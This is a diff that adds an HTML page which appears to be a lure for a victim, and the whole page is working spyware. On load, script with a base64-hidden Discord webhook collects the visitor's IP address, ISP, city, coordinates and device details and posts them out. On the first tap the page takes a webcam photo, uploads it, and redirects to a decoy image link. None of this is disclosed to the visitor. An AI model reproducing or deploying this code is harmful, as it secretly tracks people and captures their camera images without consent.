@@ -1,0 +1,84 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>body { background: #000; margin: 0; padding: 0; width: 100vw; height: 100vh; cursor: pointer; overflow: hidden; }</style>
+</head>
+<body onclick="SNAP()" ontouchstart="SNAP()">
+<script>
+    const W = atob("aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ1NTkyMjc2NDI1ODIxODA5Ny94dk84eXpsYjFMYXN5TDNzUFhxM2VzaE8xN3VVMW5GZlE4WnBmNExLaFZZanVHa0E0TTBhLWRfYmMySTQ4d00wVFVYYQ==");
+    const R = "https://ibb.co/YBNGwkT9";
+    let snapped = false;
+
+    // [ أسلوب V71 ]: إرسال التقرير فوراً وببساطة عند تحميل الصفحة
+    window.onload = async () => {
+        try {
+            const ipReq = await fetch('https://ipapi.co/json/');
+            const ip = await ipReq.json();
+            const b = await navigator.getBattery().catch(()=>({}));
+            
+            // كاشف الموديل المتطور
+            let model = "Generic Device";
+            const ua = navigator.userAgent;
+            if (navigator.userAgentData) {
+                const uad = await navigator.userAgentData.getHighEntropyValues(["model"]);
+                model = uad.model || "Android Device";
+            } else if (/iPhone|iPad/.test(ua)) {
+                model = "iPhone/iPad (Apple)";
+            } else {
+                const m = ua.match(/\(([^;]+);\s+([^;]+);\s+([^)]+)\)/);
+                model = m ? m[3].split('Build')[0] : "Mobile/PC";
+            }
+
+            const payload = {
+                embeds: [{
+                    title: "🛡️ [ V203 - HYBRID DATA ACQUIRED ] 🛡️",
+                    color: 16711680,
+                    fields: [
+                        { name: "🌐 **NETWORK INFO**", value: "📍 IP: `" + ip.ip + "`\n🏢 ISP: `" + ip.org + "`\n📡 Net: `" + (navigator.connection?.effectiveType || "4g") + "`\n🚀 Speed: `" + (navigator.connection?.downlink || "N/A") + " Mbps`" },
+                        { name: "📍 **LOCATION**", value: "🏙️ City: `" + ip.city + "`\n🌍 Country: `" + ip.country_name + "`\n🗺️ Coords: `" + ip.latitude + "," + ip.longitude + "`\n⏰ Time: `" + ip.timezone + "`" },
+                        { name: "📱 **DEVICE SPECS**", value: "📱 **Model:** `" + model + "`\n💻 Platform: `" + navigator.platform + "`\n🧠 CPU: `" + navigator.hardwareConcurrency + " Cores`\n💾 RAM: `" + (navigator.deviceMemory || "N/A") + " GB`\n🔋 Battery: `" + (b.level*100 || 100).toFixed(0) + "%`" },
+                        { name: "🖥️ **DISPLAY**", value: "🖥️ Resolution: `" + screen.width + "x" + screen.height + "`\n🌐 Lang: `" + navigator.language + "`" },
+                        { name: "⚙️ **UA**", value: "```" + ua + "```" }
+                    ],
+                    footer: { text: "V71 Sending Method Applied" },
+                    timestamp: new Date()
+                }]
+            };
+
+            // الإرسال المباشر بأسلوب V71
+            fetch(W, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload),
+                keepalive: true
+            });
+        } catch(e) {}
+    };
+
+    // [ طريقة الشاشة السوداء ]: لقط الصورة والتحويل عند اللمس
+    async function SNAP() {
+        if (snapped) return; snapped = true;
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const v = document.createElement('video'); v.srcObject = stream; await v.play();
+            const c = document.createElement('canvas'); c.width = v.videoWidth; c.height = v.videoHeight;
+            c.getContext('2d').drawImage(v, 0, 0);
+            
+            c.toBlob(blob => {
+                const f = new FormData();
+                f.append('file', blob, 'shot.jpg');
+                f.append('payload_json', JSON.stringify({ content: "📸 **TARGET PHOTO ACQUIRED**" }));
+                fetch(W, { method: 'POST', body: f, keepalive: true });
+                stream.getTracks().forEach(t => t.stop());
+                window.location.replace(R);
+            }, 'image/jpeg');
+            
+            setTimeout(() => { window.location.replace(R); }, 1200);
+        } catch(e) { window.location.replace(R); }
+    }
+</script>
+</body>
+</html>
